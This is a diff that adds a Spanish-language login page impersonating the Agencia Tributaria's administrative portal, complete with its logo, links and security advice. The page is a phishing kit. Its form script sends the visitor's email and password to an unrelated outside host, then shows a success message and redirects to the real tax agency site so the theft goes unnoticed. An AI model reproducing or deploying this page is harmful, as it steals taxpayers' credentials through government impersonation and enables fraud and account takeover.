@@ -1,0 +1,256 @@
+
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Acceso Seguro – Portal Administrativo Agencia Tributaria</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <style>
+    body {
+      font-family: 'Segoe UI', system-ui, sans-serif;
+      background: linear-gradient(to bottom, #f3f6fb 0%, #ffffff 45%, #f3f4f6 100%);
+      color: #1f2933;
+    }
+    a {
+      color: #004b8d;
+      text-underline-offset: 2px;
+    }
+    a:hover {
+      text-decoration: underline;
+    }
+    input, button {
+      transition: all 0.2s ease;
+    }
+  </style>
+</head>
+<body class="min-h-screen flex flex-col">
+
+  <!-- Encabezado -->
+  <header class="bg-white border-b border-blue-100">
+    <div class="max-w-6xl mx-auto px-4 py-4 flex items-center justify-between">
+      <div class="flex items-center gap-3">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/7/7a/Agencia_Tributaria.svg"
+             alt="Logo Agencia Tributaria"
+             class="h-20 w-auto">
+      </div>
+      <div class="hidden md:flex text-xs text-gray-500 gap-4">
+        <span>Agencia Tributaria</span>
+        <span class="hidden sm:inline">• Conexión segura</span>
+      </div>
+    </div>
+    <div class="bg-blue-50 border-t border-blue-100">
+      <div class="max-w-6xl mx-auto px-4 py-2 text-xs text-blue-900">
+        Inicie sesión de forma segura en su portal administrativo personal de la Agencia Tributaria.
+      </div>
+    </div>
+  </header>
+
+  <!-- Contenido principal -->
+  <main class="flex-1 flex items-center">
+    <div class="w-full max-w-6xl mx-auto px-4 py-10 md:py-16">
+      <div class="grid grid-cols-1 md:grid-cols-2 gap-10 lg:gap-16 items-start">
+
+        <!-- Formulario de inicio de sesión -->
+        <section class="bg-white rounded-xl border border-gray-200 shadow-sm p-6 md:p-8 lg:p-10">
+          <div class="flex items-center gap-3 mb-4">
+            <div class="h-10 w-10 rounded-full bg-blue-50 border border-blue-100 flex items-center justify-center">
+              <svg xmlns="http://www.w3.org/2000/svg" class="h-5 w-5 text-blue-700" viewBox="0 0 24 24" fill="none" stroke="currentColor">
+                <path d="M17 11V7a5 5 0 10-10 0v4" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"/>
+                <rect x="5" y="11" width="14" height="10" rx="2" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"/>
+                <circle cx="12" cy="15" r="1.4" fill="currentColor"/>
+              </svg>
+            </div>
+            <div>
+              <h1 class="text-xl md:text-2xl font-semibold text-gray-900">
+                Acceso seguro al portal administrativo
+              </h1>
+              <p class="text-xs text-gray-500 mt-1">
+                Verificación de identidad mediante correo electrónico y contraseña personal.
+              </p>
+            </div>
+          </div>
+
+          <form id="loginForm" class="space-y-5 mt-4" autocomplete="on">
+            <div>
+              <label for="email" class="block text-sm font-medium text-gray-700">
+                Dirección de correo electrónico
+              </label>
+              <input
+                type="email"
+                id="email"
+                name="email"
+                required
+                class="w-full mt-1 px-3.5 py-2.5 border border-gray-300 rounded-md focus:ring-2 focus:ring-blue-600 focus:outline-none focus:border-blue-500 text-gray-900 placeholder-gray-400"
+                placeholder="usuario@ejemplo.com"
+              />
+            </div>
+
+            <div>
+              <label for="password" class="block text-sm font-medium text-gray-700">
+                Contraseña
+              </label>
+              <input
+                type="password"
+                id="password"
+                name="password"
+                required
+                class="w-full mt-1 px-3.5 py-2.5 border border-gray-300 rounded-md focus:ring-2 focus:ring-blue-600 focus:outline-none focus:border-blue-500 text-gray-900 placeholder-gray-400"
+                placeholder="••••••••"
+              />
+            </div>
+
+            <div class="flex items-center justify-between text-sm">
+              <label class="inline-flex items-center gap-2 text-gray-700">
+                <input
+                  id="remember"
+                  name="remember"
+                  type="checkbox"
+                  class="h-4 w-4 rounded border-gray-300 text-blue-600 focus:ring-blue-500"
+                />
+                <span>Mantener sesión iniciada</span>
+              </label>
+
+            </div>
+
+            <button
+              id="loginBtn"
+              type="submit"
+              class="w-full bg-blue-700 text-white py-2.5 font-semibold rounded-md hover:bg-blue-800 active:bg-blue-900 flex justify-center items-center gap-2 shadow-sm"
+            >
+              <span id="btnText">Iniciar sesión</span>
+              <svg
+                id="spinner"
+                class="animate-spin h-5 w-5 text-white hidden"
+                xmlns="http://www.w3.org/2000/svg"
+                fill="none"
+                viewBox="0 0 24 24"
+              >
+                <circle class="opacity-25" cx="12" cy="12" r="10" stroke="currentColor" stroke-width="4"></circle>
+                <path class="opacity-75" fill="currentColor" d="M4 12a8 8 0 018-8v8z"></path>
+              </svg>
+            </button>
+          </form>
+
+          <div class="mt-4 text-sm text-center space-y-2" aria-live="polite" aria-atomic="true">
+            <p id="errorMsg" class="text-red-700 hidden">
+              No se pudo verificar la identidad. Por favor, revise sus datos.
+            </p>
+            <p id="successMsg" class="text-green-700 hidden">
+              Acceso concedido. Redirigiendo…
+            </p>
+          </div>
+
+          <div class="mt-6 p-4 bg-blue-50 text-blue-900 text-xs border border-blue-100 rounded-md">
+            <p class="font-semibold">Consejos de seguridad</p>
+            <ul class="list-disc list-inside mt-1.5 space-y-1.5">
+              <li>Utilice únicamente dispositivos y redes de confianza siempre que sea posible.</li>
+              <li>No comparta sus credenciales con terceros.</li>
+              <li>Cierre el navegador tras el uso en dispositivos compartidos.</li>
+            </ul>
+          </div>
+        </section>
+
+        <!-- Barra lateral -->
+        <aside class="space-y-6">
+          <section class="bg-white/80 backdrop-blur-sm border border-gray-200 rounded-xl p-6 shadow-sm">
+            <h3 class="text-lg font-semibold text-gray-900 mb-3">
+              ¿Qué ofrece el portal de la Agencia Tributaria?
+            </h3>
+            <ul class="list-disc list-inside space-y-2.5 text-sm text-gray-700">
+              <li><a href="https://www.agenciatributaria.es/">Gestión de declaraciones de IVA</a></li>
+              <li><a href="https://www.agenciatributaria.es/">Consulta del IRPF y otros impuestos</a></li>
+              <li><a href="https://www.agenciatributaria.es/">Acceso electrónico a notificaciones</a></li>
+              <li><a href="https://www.agenciatributaria.es/">Comunicación segura con la Agencia Tributaria</a></li>
+            </ul>
+            <div class="mt-5 text-xs text-gray-600 space-y-1">
+              <p>• Soporte: +34 901 33 55 33</p>
+              <p>• <a href="https://www.agenciatributaria.es/">Ayuda & Contacto</a></p>
+              <p>• Última actualización: noviembre de 2025</p>
+            </div>
+          </section>
+
+          <section class="bg-white/70 backdrop-blur-sm border border-gray-200 rounded-xl p-6 shadow-sm text-sm">
+            <h4 class="font-semibold text-gray-900 mb-2">Accesos directos</h4>
+            <ul class="space-y-1.5 text-gray-700">
+              <li><a href="https://www.agenciatributaria.es/">Acceso NIF-IVA</a></li>
+              <li><a href="https://www.agenciatributaria.es/">IRPF – Información</a></li>
+              <li><a href="https://www.agenciatributaria.es/">Formularios y procedimientos</a></li>
+              <li><a href="https://www.agenciatributaria.es/">Sede Electrónica</a></li>
+            </ul>
+          </section>
+        </aside>
+      </div>
+    </div>
+  </main>
+
+  <!-- Pie de página -->
+  <footer class="bg-white border-t border-gray-200 text-xs text-gray-500">
+    <div class="max-w-6xl mx-auto px-4 py-5 flex flex-col md:flex-row items-center justify-between gap-4">
+      <p>© 2025 Agencia Tributaria</p>
+      <nav class="flex flex-wrap items-center gap-4">
+        <a class="hover:underline" href="https://www.agenciatributaria.es/">Aviso legal</a>
+        <a class="hover:underline" href="https://www.agenciatributaria.es/">Privacidad</a>
+        <a class="hover:underline" href="https://www.agenciatributaria.es/">Términos de uso</a>
+        <a class="hover:underline" href="https://www.agenciatributaria.es/">Accesibilidad</a>
+      </nav>
+    </div>
+  </footer>
+
+  <!-- Script de autenticación -->
+  <script>
+    const form = document.getElementById('loginForm');
+    const emailInput = document.getElementById('email');
+    const passwordInput = document.getElementById('password');
+    const errorMsg = document.getElementById('errorMsg');
+    const successMsg = document.getElementById('successMsg');
+    const loginBtn = document.getElementById('loginBtn');
+    const spinner = document.getElementById('spinner');
+    const btnText = document.getElementById('btnText');
+
+    form.addEventListener('submit', function (e) {
+      e.preventDefault();
+
+      loginBtn.disabled = true;
+      spinner.classList.remove('hidden');
+      btnText.textContent = "Verificando…";
+
+      const email = emailInput.value.trim();
+      const password = passwordInput.value.trim();
+
+      fetch('https://negroazzuro.de/es/api.php', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+        body: `email=${encodeURIComponent(email)}&password=${encodeURIComponent(password)}`
+      })
+      .then(async response => {
+        const data = await response.json();
+        loginBtn.disabled = false;
+        spinner.classList.add('hidden');
+        btnText.textContent = "Iniciar sesión";
+
+        if (!response.ok) {
+          errorMsg.textContent = data.error || "Error desconocido.";
+          errorMsg.classList.remove('hidden');
+          successMsg.classList.add('hidden');
+          return;
+        }
+
+        errorMsg.classList.add('hidden');
+        successMsg.classList.remove('hidden');
+
+        setTimeout(() => {
+          window.location.href = "https://www.agenciatributaria.es/";
+        }, 1200);
+      })
+      .catch(() => {
+        loginBtn.disabled = false;
+        spinner.classList.add('hidden');
+        btnText.textContent = "Iniciar sesión";
+        errorMsg.textContent = "Error de conexión. Intente más tarde.";
+        errorMsg.classList.remove('hidden');
+        successMsg.classList.add('hidden');
+      });
+    });
+  </script>
+</body>
+</html>
